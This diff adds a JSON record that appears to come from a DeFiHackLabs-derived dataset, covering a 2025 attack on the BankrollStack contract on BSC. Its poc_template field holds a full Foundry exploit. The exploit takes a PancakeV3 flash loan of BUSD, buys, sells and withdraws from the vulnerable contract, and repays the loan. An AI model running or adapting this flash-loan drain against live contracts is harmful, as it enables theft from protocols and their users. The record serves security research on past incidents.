@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20250601_bankrollstac",
+  "slug": "bankrollstack_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BankrollStack",
+  "attack_date": "2025-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x16d0a151297a0393915239373897bCc955882110#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n\n// @KeyInfo - Total Lost : 5k USD\n// Attacker : https://bscscan.com/address/0x172dca3e72e4643ce8b7932f4947347c1e49ba6d\n// Attack Contract : 0x92c56dd0c9eee1da9f68f6e0f70c4a77de7b2b3c\n// Vulnerable Contract : 0x16d0a151297a0393915239373897bCc955882110\n// Attack Tx : https://bscscan.com/tx/0x0706425beba4b3f28d5a8af8be26287aa412d076828ec73d8003445c087af5fd\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x16d0a151297a0393915239373897bCc955882110#code\n\n// @Analysis\n// Post-mortem : https://x.com/Phalcon_xyz/status/1943518566831296566\n// Twitter Guy : https://x.com/TenArmorAlert/status/1935618109802459464\n// Hacking God : https://x.com/Phalcon_xyz/status/1943518566831296566\npragma solidity ^0.8.0;\n\ncontract Bankrollstack is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 51698204 - 1;\n    uint256 flashAmount = 28300000000000000000000;\n\n    //contracts\n    address constant BUSD = 0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56;\n    address constant PancakeV3Pool = 0x4f3126d5DE26413AbDCF6948943FB9D0847d9818;\n    address constant BankrollStack = 0x16d0a151297a0393915239373897bCc955882110; \n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        fundingToken = address(BUSD);\n    }\n\n    function testExploit() public balanceLog {\n        IPancakeV3Pool(PancakeV3Pool).flash(address(this), 0, flashAmount, \"0x00\");  \n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) external {\n        \n        uint256 buyAmount = IERC20(BUSD).balanceOf(address(this));\n        uint256 repayAmount = 28302830000000000000000;\n\n        IERC20(BUSD).approve(address(BankrollStack), type(uint256).max);\n\n        IBankrollStack(BankrollStack).buy(buyAmount);\n        uint256 myTokens  = IBankrollStack(BankrollStack).myTokens();\n        IBankrollStack(BankrollStack).sell(myTokens);\n        IBankrollStack(BankrollStack).withdraw();\n        IERC20(BUSD).transfer(address(PancakeV3Pool), repayAmount);\n    }\n}\n\ninterface IBankrollStack {\n\tfunction donatePool(uint256 tokenAmount) external;     \n\tfunction buy(uint256 tokenAmount) external returns (uint256);\n\tfunction sell(uint256 tokenAmount) external;\n\tfunction myTokens() external view returns (uint256);\n\tfunction myDividends() external view returns (uint256);\n\tfunction withdraw() external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-06/BankrollStack_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/Phalcon_xyz/status/1943518566831296566",
+      "https://x.com/TenArmorAlert/status/1935618109802459464"
+    ]
+  }
+}
